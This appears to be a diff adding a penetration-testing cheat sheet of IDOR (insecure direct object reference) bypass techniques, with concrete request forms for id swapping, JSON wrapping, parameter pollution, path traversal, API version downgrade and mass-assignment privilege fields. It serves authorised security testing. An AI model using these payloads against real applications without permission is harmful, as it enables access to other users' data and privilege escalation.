@@ -1,0 +1,38 @@
+# IDOR manipulation + bypass catalog (concrete forms). Source: HackTricks IDOR + SnailSploit.
+# Try these when a direct id swap is denied. Keep your own valid session throughout.
+
+## Shape / value manipulation
+id=1            -> id=2                      # direct
+GET /api/messages        -> GET /api/messages?user_id=<victim>   # add a missing id
+account_id=<uuid>        -> account_id=123    # numeric <-> non-numeric substitution
+album_id=..              -> account_id=..      # parameter-name replacement
+{"id":19}                -> {"id":[19]}        # array wrapping
+{"id":111}               -> {"id":{"id":111}}  # JSON object wrapping
+/api/document/MjQ2        -> /api/document/MjQ3 # base64 decode("246")->modify->("247")
+/resource/123            -> /resource/123.json # file-type manipulation (.json/.xml/.config)
+/api/users/123           -> /api/users/*       # wildcard (rare)
+
+## HTTP method / content-type
+GET /api/users/123       -> POST /api/users/123 (or PUT)
+Content-Type: application/json -> application/xml
+
+## Parameter pollution (server picks first/last differently)
+GET /api/document?id=<attacker>&id=<victim>
+GET /api/users?user_id=<attacker>[]&user_id=<victim>[]
+{"user_id":"<attacker>", "user_id":"<victim>"}     # JSON duplicate keys
+
+## Path normalization / traversal
+/admin/profile           -> /ADMIN/profile          # mixed case
+POST /users/delete/MY_ID/../VICTIM_ID               # dot-segment in id
+                         %2F / .. / mixed-case URL-encoding to dodge router checks
+
+## Outdated API version
+GET /v3/users/123 -> 403     GET /v1/users/123 -> 200
+
+## Mass-assignment flavor (add fields not in the schema)
+{"name":"John", "role":"admin", "user_id":"<victim>", "is_admin":true}
+# also test case variants: userId / user_id / UserId / USER_ID  and nested:
+{"profile":{"name":"John","owner_id":"<attacker>","target_id":"<victim>"}}
+
+## Request smuggling (advanced) — inject a victim id into the back-end request when the
+## front-end strips it (CL.TE / TE.CL). See ../../request_smuggling if present.
